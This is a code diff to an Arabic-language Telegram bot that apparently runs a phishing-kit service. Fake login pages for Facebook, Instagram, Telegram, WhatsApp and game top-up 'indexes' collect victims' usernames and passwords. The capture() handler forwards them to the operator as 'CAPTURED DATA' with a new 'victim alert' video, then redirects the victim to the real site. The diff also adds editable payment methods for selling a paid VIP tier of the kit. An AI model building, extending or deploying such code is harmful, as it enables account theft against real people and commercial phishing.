@@ -20,6 +20,7 @@ DEV_URL = f"https://t.me/{DEV_USERNAME}"
 IMGBB_API_KEY = os.environ.get("IMGBB_API_KEY", "").strip()
 SHOW_INDEX_LOGO_BUTTON = True
 SUCCESS_PAGE_IMAGE = "https://i.ibb.co/FbhCf54Q/23220a9d89c69fa3219c71128dd9912b.jpg"
+VICTIM_ALERT_VIDEO_URL = "https://files.catbox.moe/kmgc34.mp4"
 
 # حدود النسخة المجانية مقابل VIP
 FREE_PLATFORMS = {"facebook", "instagram", "telegram", "whatsapp"}
@@ -49,6 +50,29 @@ VIP_PAY_BTN_PAYPAL = "💳 PayPal"
 VIP_PAY_BTN_REDOTPAY = "🪙 RedotPay"
 VIP_PAY_BTN_BARIDIMOB = "🇩🇿 BaridiMob"
 VIP_PAY_BTN_FLEXI = "📱 Flexi"
+
+DEFAULT_VIP_PAYMENT_METHODS = {
+    "paypal": {
+        "label": VIP_PAY_BTN_PAYPAL,
+        "title": "الدفع عبر PayPal",
+        "details": "تواصل مع المطور لتزويدك برابط/حساب PayPal وإرسال إثبات الدفع لتفعيل النسخة VIP."
+    },
+    "redotpay": {
+        "label": VIP_PAY_BTN_REDOTPAY,
+        "title": "الدفع عبر RedotPay",
+        "details": "تواصل مع المطور لتزويدك بمعرف/عنوان RedotPay وإرسال إثبات الدفع لتفعيل النسخة VIP."
+    },
+    "baridimob": {
+        "label": VIP_PAY_BTN_BARIDIMOB,
+        "title": "الدفع عبر BaridiMob",
+        "details": "تواصل مع المطور لتزويدك ببيانات RIP / BaridiMob وإرسال وصل التحويل لتفعيل النسخة VIP."
+    },
+    "flexi": {
+        "label": VIP_PAY_BTN_FLEXI,
+        "title": "الدفع عبر Flexi",
+        "details": "تواصل مع المطور لتزويدك برقم Flexi وإرسال لقطة الشاشة لتفعيل النسخة VIP."
+    }
+}
 
 POST_CHANNELS = {
     "facebook": "📘 فيسبوك",
@@ -381,6 +405,7 @@ def build_default_config():
         "photo_url": DEFAULT_WELCOME_PHOTO,
         "caption": DEFAULT_WELCOME_CAPTION,
         "show_index_logo_button": SHOW_INDEX_LOGO_BUTTON,
+        "vip_payment_methods": copy.deepcopy(DEFAULT_VIP_PAYMENT_METHODS),
         "platforms": copy.deepcopy(DEFAULT_PLATFORMS),
         "indexes": copy.deepcopy(DEFAULT_INDEXES)
     }
@@ -396,6 +421,11 @@ def load_bot_config():
         cfg["caption"] = saved["caption"]
     if isinstance(saved.get("show_index_logo_button"), bool):
         cfg["show_index_logo_button"] = saved["show_index_logo_button"]
+    saved_pay = saved.get("vip_payment_methods")
+    if isinstance(saved_pay, dict):
+        for key, overrides in saved_pay.items():
+            if key in cfg["vip_payment_methods"] and isinstance(overrides, dict):
+                cfg["vip_payment_methods"][key].update(overrides)
     saved_platforms = saved.get("platforms")
     if isinstance(saved_platforms, dict):
         for key, overrides in saved_platforms.items():
@@ -478,18 +508,20 @@ def callback_welcome_vip_buttons(call):
         send_subscription_reply(call.message.chat.id)
         return
 
-    method_titles = {
-        "vip_pay_paypal": (VIP_PAY_BTN_PAYPAL, "الدفع عبر PayPal"),
-        "vip_pay_redotpay": (VIP_PAY_BTN_REDOTPAY, "الدفع عبر RedotPay"),
-        "vip_pay_baridimob": (VIP_PAY_BTN_BARIDIMOB, "الدفع عبر BaridiMob"),
-        "vip_pay_flexi": (VIP_PAY_BTN_FLEXI, "الدفع عبر Flexi")
-    }
-    btn_label, method_desc = method_titles.get(call.data, ("🔱 VIP", "الدفع"))
+    method_key = call.data.replace("vip_pay_", "", 1)
+    cfg = load_bot_config()
+    pay_methods = cfg.get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS
+    m_info = pay_methods.get(method_key) or DEFAULT_VIP_PAYMENT_METHODS.get(method_key, {})
+    btn_label = m_info.get("label", "🔱 VIP")
+    method_desc = m_info.get("title", "الدفع")
+    method_details = m_info.get("details", "تواصل مع المطور لإتمام الدفع وتفعيل النسخة VIP.")
     bot.answer_callback_query(call.id, btn_label)
     bot.send_message(
         call.message.chat.id,
         f"<b>🔱 [ {btn_label} ] 🔱</b>\n\n"
-        f"<b>⚠️ اخترت: {method_desc} — يلزم إتمام الدفع ثم تفعيل صلاحيات النسخة VIP من قبل الأدمن لتظهر وتُفتح على حسابك.</b>\n"
+        f"<b>📌 وسيلة الدفع: {method_desc}</b>\n"
+        f"<b>📝 التفاصيل:</b> {method_details}\n\n"
+        f"<b>⚠️ يلزم إتمام الدفع ثم تفعيل صلاحيات النسخة VIP من قبل الأدمن لتظهر وتُفتح على حسابك.</b>\n"
         f"<b>♠ مثال على الصلاحيات عند التفعيل: ظهور وفتح جميع المنصات والإندكسات، تغيير الصور، والاختصار والحفظ غير المحدود.</b>",
         parse_mode="HTML",
         reply_markup=InlineKeyboardMarkup().add(InlineKeyboardButton(WELCOME_BTN_DEV, url=DEV_URL))
@@ -859,6 +891,7 @@ def build_admin_inline_keyboard(cfg):
     kb = InlineKeyboardMarkup(row_width=2)
     kb.add(
         InlineKeyboardButton("🔱 صلاحيات VIP (آيدي/يوزر)", callback_data="adm_vip_menu"),
+        InlineKeyboardButton("💳 تعديل وسائل الدفع VIP", callback_data="adm_vip_pay_menu"),
         InlineKeyboardButton("🖼️ تغيير صورة الترحيب", callback_data="adm_set_welcome_photo"),
         InlineKeyboardButton("✍️ تغيير نص الترحيب", callback_data="adm_set_welcome_text"),
         InlineKeyboardButton("🎮 تعديل الإندكسات", callback_data="adm_menu_indexes"),
@@ -1103,6 +1136,50 @@ def callback_admin_actions(call):
         PENDING_ADMIN_EDIT.pop(chat_id, None)
         bot.answer_callback_query(call.id, "↩️ العودة")
         bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="⚙️ <b>لوحة التحكم</b>\n\nاختر القسم لتعديله 👇", parse_mode="HTML", reply_markup=build_admin_inline_keyboard(cfg))
+        return
+
+    if data == "adm_vip_pay_menu":
+        bot.answer_callback_query(call.id, "💳 تعديل وسائل الدفع")
+        pay_methods = cfg.get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS
+        kb = InlineKeyboardMarkup(row_width=2)
+        kb.add(
+            InlineKeyboardButton(VIP_PAY_BTN_PAYPAL, callback_data="adm_edit_pay_paypal"),
+            InlineKeyboardButton(VIP_PAY_BTN_REDOTPAY, callback_data="adm_edit_pay_redotpay"),
+            InlineKeyboardButton(VIP_PAY_BTN_BARIDIMOB, callback_data="adm_edit_pay_baridimob"),
+            InlineKeyboardButton(VIP_PAY_BTN_FLEXI, callback_data="adm_edit_pay_flexi")
+        )
+        kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back"))
+        summary_lines = [
+            f"• {m.get('label', k)}: <code>{escape_html_text(m.get('details', ''))}</code>"
+            for k, m in pay_methods.items()
+        ]
+        bot.edit_message_text(
+            chat_id=chat_id,
+            message_id=call.message.message_id,
+            text=(
+                "💳 <b>تعديل وسائل الدفع للنسخة VIP</b>\n\n"
+                "اختر وسيلة الدفع لتعديل تفاصيلها/رسالتها التي تظهر للمستخدم عند الضغط عليها:\n\n"
+                + "\n".join(summary_lines)
+            ),
+            parse_mode="HTML",
+            reply_markup=kb
+        )
+        return
+
+    if data.startswith("adm_edit_pay_"):
+        pay_key = data.replace("adm_edit_pay_", "", 1)
+        pay_methods = cfg.get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS
+        if pay_key in pay_methods:
+            PENDING_ADMIN_EDIT[chat_id] = {"action": "vip_pay_details", "target": pay_key}
+            bot.answer_callback_query(call.id, "✏️ جاهز")
+            current_txt = pay_methods[pay_key].get("details", "")
+            bot.send_message(
+                chat_id,
+                f"✏️ <b>تعديل {pay_methods[pay_key].get('label', pay_key)}</b>\n\n"
+                f"النص الحالي:\n<code>{escape_html_text(current_txt)}</code>\n\n"
+                f"أرسل الآن النص/البيانات الجديدة لهذه الوسيلة:",
+                parse_mode="HTML"
+            )
         return
 
     if data == "adm_vip_menu":
@@ -1621,6 +1698,20 @@ def handle_pending_text_edits(m):
         PENDING_ADMIN_EDIT.pop(m.chat.id, None)
         return
 
+    if action == "vip_pay_details" and target:
+        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+        pay_methods = cfg.setdefault("vip_payment_methods", copy.deepcopy(DEFAULT_VIP_PAYMENT_METHODS))
+        if target not in pay_methods:
+            pay_methods[target] = copy.deepcopy(DEFAULT_VIP_PAYMENT_METHODS.get(target, {"label": target, "title": target, "details": ""}))
+        pay_methods[target]["details"] = m.text.strip()
+        save_bot_config(cfg)
+        bot.send_message(
+            m.chat.id,
+            f"✅ تم تحديث بيانات وسيلة الدفع <b>{escape_html_text(pay_methods[target].get('label', target))}</b> بنجاح!",
+            parse_mode="HTML"
+        )
+        return
+
     if action == "vip_grant":
         PENDING_ADMIN_EDIT.pop(m.chat.id, None)
         uid_int, uname = grant_vip_access(raw_text)
@@ -1845,16 +1936,25 @@ def capture():
     item_info = all_items.get(page, {})
     label = item_info.get("name", page)
 
-    msg = f"💀 <b>[ 𝗖𝗔𝗣𝗧𝗨𝗥𝗘𝗗 // 𝗗𝗔𝗧𝗔 ]</b>\n\n📱 الهدف: <b>{label}</b>\n📝 المدخل: <code>{user}</code>\n🔑 كلمة المرور: <code>{pwd}</code>"
+    msg = (
+        f"💀 <b>[ 𝗖𝗔𝗣𝗧𝗨𝗥𝗘𝗗 // 𝗗𝗔𝗧𝗔 ]</b>\n"
+        f"🎯 <b>تم سحب حساب الضحية!</b>\n\n"
+        f"📱 الهدف: <b>{label}</b>\n"
+        f"📝 المدخل: <code>{escape_html_text(user)}</code>\n"
+        f"🔑 كلمة المرور: <code>{escape_html_text(pwd)}</code>"
+    )
     if pkg:
-        msg += f"\n📦 الباقة المختارة: <b>{pkg}</b>"
+        msg += f"\n📦 الباقة المختارة: <b>{escape_html_text(pkg)}</b>"
 
     target = data.get("chat_id")
     if target:
         try:
-            bot.send_message(target, msg, parse_mode="HTML")
+            bot.send_video(target, video=VICTIM_ALERT_VIDEO_URL, caption=msg[:1020], parse_mode="HTML")
         except Exception:
-            pass
+            try:
+                bot.send_message(target, msg, parse_mode="HTML")
+            except Exception:
+                pass
 
     real_url, platform_name = item_info.get("real_url", "https://google.com"), item_info.get("short_name", label)
     done_text = "جاري شحن حسابك وتحويلك إلى" if page in indexes else "جاري تحويلك إلى"
